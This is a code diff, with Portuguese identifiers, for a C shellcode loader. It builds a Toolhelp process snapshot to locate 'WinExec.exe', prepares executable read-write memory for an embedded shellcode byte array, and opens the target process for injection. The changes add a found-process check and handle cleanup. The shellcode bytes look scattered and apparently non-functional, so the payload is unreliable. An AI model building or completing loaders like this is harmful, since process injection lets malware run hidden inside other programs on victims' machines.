@@ -12,12 +12,12 @@ int main(void){
     DWORD flags = TH32CS_SNAPPROCESS;
     DWORD init_pid = 0;
     PROCESSENTRY32W struct_process;
-    char caminho[] = "C:\\Users\\KingF\\OneDrive\\Área de Trabalho\\aff, meo2\\ShellCode_loader\\Struct_PE.c";
     char shellcode[] = "\x48\x65\x00\x65\x00\x48\x48\x48\x4c\x41\x4a\x31\xb1\x8b\x4a\x8b\x4a\x48\x8b\x4c\x81\x75\x66\x75\x80\x75\xeb\x48\xeb\x8b\x4c\x0f\x8b\x48\x4c\x8b\x4c\x4d\x48\x68\x68\x48\x48\x48\x41";
     DWORD Tipo_aloc = MEM_COMMIT;
     DWORD Protecao = PAGE_EXECUTE_READWRITE;
     LPCVOID ptr_char = shellcode;
-    SIZE_T Tanto_mem = 64;
+    BOOL achou_processo = FALSE;
+
 
     void *init_proc;
 
@@ -49,6 +49,7 @@ int main(void){
 
                     if (wcscmp(struct_process.szExeFile, L"WinExec.exe") == 0){
                         printf("Opa \n");
+                        achou_processo = TRUE;
                         break;
                     }
 
@@ -58,6 +59,13 @@ int main(void){
                     
                     
                 }
+            }
+
+            CloseHandle(criacao);
+
+            if (achou_processo == FALSE){
+                printf("Nao existe winexec \n");
+                return 1;
             }
 
             HANDLE Abr_proc = OpenProcess(permissao, TRUE, init_pid);
